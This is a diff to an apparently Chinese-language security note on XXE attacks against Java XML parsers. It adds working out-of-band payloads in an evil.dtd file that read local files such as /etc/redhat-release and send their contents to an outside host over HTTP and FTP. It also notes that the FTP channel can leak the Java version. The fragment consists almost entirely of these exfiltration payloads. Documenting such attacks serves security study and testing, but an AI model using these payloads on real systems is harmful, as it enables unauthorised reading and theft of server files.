@@ -154,11 +154,19 @@ payloads：
 
 evil.dtd代码：
 
+http协议：
+```
+<!ENTITY % data SYSTEM "file:///tmp/x">
+<!ENTITY % payload "<!ENTITY &#37; send SYSTEM 'http://test.joychou.org/?data=%data;'>">
+%payload;
+%send;
+```
+ftp协议：
 ```dtd
-<!ENTITY % payload SYSTEM "file:///etc/redhat-release">
-<!ENTITY % int "<!ENTITY &#37; trick SYSTEM 'ftp://fakeuser:fakepass@test.joychou.org:2121/%payload;'>">
-%int;
-%trick;
+<!ENTITY % data SYSTEM "file:///etc/redhat-release">
+<!ENTITY % payload "<!ENTITY &#37; send SYSTEM 'ftp://fakeuser:fakepass@test.joychou.org:2121/%data;'>">
+%payload;
+%send;
 ```
 或者将`%payload;`放在ftp的username或者password处。如果ftp不跟用户名或者密码`ftp://test.joychou.org:2121/%payload;`，利用FTP协议会接收到Java的版本。
 
